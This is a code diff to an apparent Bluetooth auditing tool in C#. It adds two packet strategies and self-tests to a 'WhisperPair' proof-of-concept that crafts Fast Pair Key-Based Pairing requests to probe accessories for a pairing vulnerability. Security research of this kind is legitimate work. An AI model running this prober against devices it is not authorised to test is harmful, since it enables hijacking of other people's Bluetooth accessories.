@@ -446,10 +446,12 @@ namespace BluetoothAuditor;
 /// </summary>
 public enum WhisperPairStrategy
 {
-    RawKbp,         // 0x00 0x11 | adresă | salt(8) - cea mai comună implementare vulnerabilă
-    RawWithSeeker,  // 0x00 0x11 | adresă | adresă seeker(6) | salt(2)
-    Retroactive,    // 0x00 0x0A | adresă | seeker(6) | salt(2)
-    Extended        // 0x00 0x10 | adresă | salt(8) - răspuns extins
+    RawKbp,              // 0x00 0x11 | adresă | salt(8) - cea mai comună implementare vulnerabilă
+    RawWithSeeker,       // 0x00 0x11 | adresă | adresă seeker(6) | salt(2)
+    Retroactive,         // 0x00 0x0A | adresă | seeker(6) | salt(2)
+    Extended,            // 0x00 0x10 | adresă | salt(8) - răspuns extins
+    NoFlags,             // 0x00 0x00 | adresă | salt(8) - fără niciun flag
+    InitiateBondingOnly  // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
 }
 
 public sealed class WhisperPairResult
@@ -495,6 +497,8 @@ public static class KeyBasedPairingProber
             WhisperPairStrategy.RawKbp or WhisperPairStrategy.RawWithSeeker => 0x11,
             WhisperPairStrategy.Retroactive => 0x0A,
             WhisperPairStrategy.Extended => 0x10,
+            WhisperPairStrategy.NoFlags => 0x00,
+            WhisperPairStrategy.InitiateBondingOnly => 0x01,
             _ => throw new ArgumentOutOfRangeException(nameof(strategy))
         };
 
@@ -748,7 +752,6 @@ public static class KeyBasedPairingProber
                         : GattClientCharacteristicConfigurationDescriptorValue.Indicate;
 
                     var cccd = await ch.WriteClientCharacteristicConfigurationDescriptorAsync(mode);
-                    result.Attempts.Add($"CCCD {ch.Uuid} -> {mode}: {cccd}");
                     Console.WriteLine($"  -> [WHISPER-POC] CCCD {ch.Uuid} -> {mode}: {cccd}");
 
                     if (cccd == GattCommunicationStatus.Success)
@@ -769,6 +772,8 @@ public static class KeyBasedPairingProber
                     WhisperPairStrategy.RawKbp,
                     WhisperPairStrategy.Retroactive,
                     WhisperPairStrategy.Extended,
+                    WhisperPairStrategy.NoFlags,
+                    WhisperPairStrategy.InitiateBondingOnly,
                     WhisperPairStrategy.RawWithSeeker
                 };
 
@@ -914,6 +919,16 @@ public static class WhisperPairSelfTest
         var (extended, _) = KeyBasedPairingProber.BuildRequest(
             WhisperPairStrategy.Extended, "C4022CE2AD64");
         Check(results, "EXT.flags", extended[1] == 0x10);
+
+        var (noFlags, _) = KeyBasedPairingProber.BuildRequest(
+            WhisperPairStrategy.NoFlags, "C4022CE2AD64");
+        Check(results, "NOFLAGS.flags", noFlags[1] == 0x00);
+        Check(results, "NOFLAGS.address", Convert.ToHexString(noFlags, 2, 6) == "C4022CE2AD64");
+
+        var (bondOnly, _) = KeyBasedPairingProber.BuildRequest(
+            WhisperPairStrategy.InitiateBondingOnly, "C4022CE2AD64");
+        Check(results, "BONDONLY.flags", bondOnly[1] == 0x01);
+        Check(results, "BONDONLY.salt", Convert.ToHexString(bondOnly, 8, 8) != "0000000000000000");
 
         // Răspuns standard: [0x01][BR/EDR addr x6]
         byte[] standard = Convert.FromHexString("01A457A0DA601D000000000000000000");
